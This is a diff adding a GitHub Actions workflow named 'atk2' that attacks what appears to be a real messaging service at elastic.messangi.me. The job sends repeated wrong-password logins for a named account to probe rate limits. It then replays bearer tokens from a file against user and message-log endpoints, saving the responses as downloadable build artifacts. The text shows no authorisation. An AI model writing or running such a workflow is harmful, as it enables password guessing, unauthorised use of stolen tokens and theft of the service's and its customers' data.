@@ -1,0 +1,32 @@
+name: atk2
+on: workflow_dispatch
+jobs:
+  atk:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: run
+        run: |
+          mkdir -p out
+          echo "== rate limit ==" > out/summary.txt
+          for i in $(seq 1 12); do
+            c=$(curl -sk -o /dev/null -w "%{http_code}" -X POST -H 'Content-Type: application/json' -d "{\"username\":\"gcbank-smpp\",\"password\":\"wrong$i\"}" https://elastic.messangi.me/kingslanding/login)
+            echo -n "$c " >> out/summary.txt
+          done
+          echo >> out/summary.txt
+          echo "== tokens ==" >> out/summary.txt
+          n=0
+          while read -r t; do
+            [ -z "$t" ] && continue
+            n=$((n+1))
+            for ep in "kingslanding/v2/myself" "missandei/v2/mlog?limit=3"; do
+              c=$(curl -sk -o /tmp/o -w "%{http_code}" -H "Authorization: Bearer $t" "https://elastic.messangi.me/$ep")
+              echo "T$n $ep -> $c :: $(head -c 200 /tmp/o | tr -d '\n')" >> out/summary.txt
+              cp /tmp/o "out/t${n}_$(echo $ep | tr '/?=&' '____').txt"
+            done
+          done < tokens.txt
+          echo "done n=$n" >> out/summary.txt
+      - uses: actions/upload-artifact@v4
+        with:
+          name: results
+          path: out/
